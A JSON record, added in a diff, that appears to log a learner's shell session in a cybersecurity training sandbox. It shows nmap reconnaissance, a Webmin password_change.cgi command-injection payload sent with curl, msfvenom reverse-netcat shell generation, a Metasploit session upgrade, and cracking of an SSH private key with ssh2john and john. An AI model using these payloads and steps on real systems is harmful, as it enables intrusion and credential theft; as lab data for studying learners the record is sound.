@@ -1,0 +1,425 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-694-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651668265.657,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ping 172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "curl 172.18.1.5",
+   "t_start": 8.34500002861023,
+   "t_enter": 8.34500002861023,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "curl 172.18.1.5",
+   "t_start": 14.827999830245972,
+   "t_enter": 14.827999830245972,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap 172.18.1.5",
+   "t_start": 23.317999839782715,
+   "t_enter": 23.317999839782715,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "curl 172.18.1.5:10000",
+   "t_start": 62.08699989318848,
+   "t_enter": 62.08699989318848,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "nmap --help",
+   "t_start": 312.41100001335144,
+   "t_enter": 312.41100001335144,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 363.65499997138977,
+   "t_enter": 363.65499997138977,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap -sV -p 10000 172.18.1.5",
+   "t_start": 408.08399987220764,
+   "t_enter": 408.08399987220764,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "curl -ks $URI'/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo '$FLAG'&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: '$URI'/session_login.cgi'",
+   "t_start": 681.8819999694824,
+   "t_enter": 681.8819999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "export URI=172.18.1.5:10000",
+   "t_start": 698.8780000209808,
+   "t_enter": 698.8780000209808,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "echo $URI",
+   "t_start": 702.0230000019073,
+   "t_enter": 702.0230000019073,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "curl -ks $URI'/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo '$FLAG'&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: '$URI'/session_login.cgi'",
+   "t_start": 704.8090000152588,
+   "t_enter": 704.8090000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "was linked to from an unknown URL, which appears to be outside the Webmin server.",
+   "t_start": 752.7990000247955,
+   "t_enter": 752.7990000247955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "was linked to from an unknown URL, which appears to be outside the Webmin server.",
+   "t_start": 752.8239998817444,
+   "t_enter": 752.8239998817444,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "FLAG=\"f3a0c13c3765137bcde68572707ae5c0\"",
+   "t_start": 760.8680000305176,
+   "t_enter": 760.8680000305176,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "FLAG=\"f3a0c13c3765137bcde68572707ae5c0\"",
+   "t_start": 760.9029998779297,
+   "t_enter": 760.9029998779297,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "curl -ks $URI'/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo '$FLAG'&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: '$URI'/session_login.cgi'",
+   "t_start": 764.9700000286102,
+   "t_enter": 764.9700000286102,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "msfvenom -p cmd/unix/reverse_netcat lhost=",
+   "t_start": 1024.0079998970032,
+   "t_enter": 1024.0079998970032,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "msfvenom -p cmd/unix/reverse_netcat lhost=172.18.1.5 lport=4444",
+   "t_start": 1065.3469998836517,
+   "t_enter": 1065.3469998836517,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "msfvenom -p cmd/unix/reverse_netcat lhost=172.18.1.5 lport=4444",
+   "t_start": 1371.718999862671,
+   "t_enter": 1371.718999862671,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "curl -ks $URI'/password_change.cgi' \\",
+   "t_start": 1373.5409998893738,
+   "t_enter": 1373.5409998893738,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "curl -ks $URI'/password_change.cgi' \\",
+   "t_start": 1373.5769999027252,
+   "t_enter": 1373.5769999027252,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "curl -ks $URI'/password_change.cgi' \\",
+   "t_start": 1376.598000049591,
+   "t_enter": 1376.598000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "curl -ks $URI'/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=ls /root/&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: '$URI'/session_login.cgi'",
+   "t_start": 1405.6719999313354,
+   "t_enter": 1405.6719999313354,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "ls -la",
+   "t_start": 2630.6859998703003,
+   "t_enter": 2630.6859998703003,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "nano eve_id_rsa",
+   "t_start": 2668.430999994278,
+   "t_enter": 2668.430999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "nano eve_id_rsa",
+   "t_start": 2697.829999923706,
+   "t_enter": 2697.829999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "vim eve_id_rsa",
+   "t_start": 2720.7549998760223,
+   "t_enter": 2720.7549998760223,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "background",
+   "t_start": 2800.483999967575,
+   "t_enter": 2800.483999967575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "msf6",
+   "t_start": 2804.4379999637604,
+   "t_enter": 2804.4379999637604,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "msf > sessions -u 1",
+   "t_start": 2828.396999835968,
+   "t_enter": 2828.396999835968,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "msf > sessions -u 1",
+   "t_start": 2993.830999851227,
+   "t_enter": 2993.830999851227,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "ls -la",
+   "t_start": 2998.4619998931885,
+   "t_enter": 2998.4619998931885,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "cd /kali",
+   "t_start": 3003.9049999713898,
+   "t_enter": 3003.9049999713898,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "cd /kali/",
+   "t_start": 3012.4539999961853,
+   "t_enter": 3012.4539999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "cd /",
+   "t_start": 3021.9210000038147,
+   "t_enter": 3021.9210000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "ll",
+   "t_start": 3022.550999879837,
+   "t_enter": 3022.550999879837,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "cd ~",
+   "t_start": 3033.9649999141693,
+   "t_enter": 3033.9649999141693,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "ll",
+   "t_start": 3034.87299990654,
+   "t_enter": 3034.87299990654,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "python ssh2john.py",
+   "t_start": 3046.7829999923706,
+   "t_enter": 3046.7829999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "python ssh2john.py id_rsa",
+   "t_start": 3051.649999856949,
+   "t_enter": 3051.649999856949,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "python ssh2john.py id_rsa > translated.txt",
+   "t_start": 3072.0549998283386,
+   "t_enter": 3072.0549998283386,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "john",
+   "t_start": 3074.6210000514984,
+   "t_enter": 3074.6210000514984,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "john translated.txt",
+   "t_start": 3106.2389998435974,
+   "t_enter": 3106.2389998435974,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "ll",
+   "t_start": 3112.0709998607635,
+   "t_enter": 3112.0709998607635,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt translated.txt",
+   "t_start": 3151.9960000514984,
+   "t_enter": 3151.9960000514984,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
